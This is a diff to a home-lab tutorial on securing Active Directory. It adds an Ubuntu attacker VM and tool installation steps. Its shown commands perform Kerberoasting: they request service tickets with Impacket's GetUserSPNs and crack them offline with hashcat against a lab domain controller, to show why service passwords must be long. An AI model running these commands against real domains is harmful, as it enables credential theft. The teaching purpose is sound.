@@ -40,11 +40,12 @@ Domain admins only log in to domain controllers. Server admins only to servers. 
 
 No Windows Server handy, or on an Apple silicon Mac? See [Setup](../SETUP.md) first. Once you're comfortable, [GOAD](https://github.com/Orange-Cyberdefense/GOAD) is a ready made vulnerable AD lab for a strong machine.
 
-You need two VMs: a **Windows Server** evaluation copy as the domain controller, and a **Windows 10 or 11** client. The client has to be Pro or Enterprise, because Home can't join a domain.
+You need two Windows VMs and one small Linux one: a **Windows Server** evaluation copy as the domain controller, and a **Windows 10 or 11** client. The client has to be Pro or Enterprise, because Home can't join a domain. The third is your Ubuntu VM from Setup, for the attacker's tools. Together they want about 10 GB of memory.
 
 1. Install both on NAT, let them update, and **activate the server copy while it's online**. An evaluation server that isn't activated within 10 days starts shutting itself down
-2. Switch both to a host only network
-3. Snapshot both
+2. On the Ubuntu VM, install the tools while it still has internet: `sudo apt install -y pipx hashcat pocl-opencl-icd && pipx install impacket && pipx ensurepath`, then log in again
+3. Switch all three to a host only network
+4. Snapshot them
 
 On the server, in an admin PowerShell. Check the adapter's name with `Get-NetAdapter` first:
 
@@ -87,14 +88,16 @@ New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken `
 klist
 ```
 
-Now see why the password matters. From a Linux VM on the same lab network, Impacket asks for the ticket and saves it, and Hashcat guesses against it offline:
+Now see why the password matters. From the Ubuntu VM, Impacket asks for the ticket and saves it, and Hashcat guesses against it offline:
 
 ```bash
-impacket-GetUserSPNs lab.example/normaluser -dc-ip 192.168.56.10 -request -outputfile ticket.txt
+GetUserSPNs.py lab.example/normaluser -dc-ip 192.168.56.10 -request -outputfile ticket.txt
 echo "Summer2026!" > words.txt
 head -c 30 ticket.txt                       # $krb5tgs$23$ is RC4, $krb5tgs$18$ is AES256
 hashcat -m 13100 ticket.txt words.txt       # RC4. For AES256 use -m 19700
 ```
+
+If the ticket request fails with a clock error, set the Linux VM's time to match the server. Kerberos allows five minutes of difference.
 
 The guess works, because the password was in the list. Change it to 30 random characters, ask again, and no list on earth helps. Try AES too and compare the speed Hashcat reports.
 
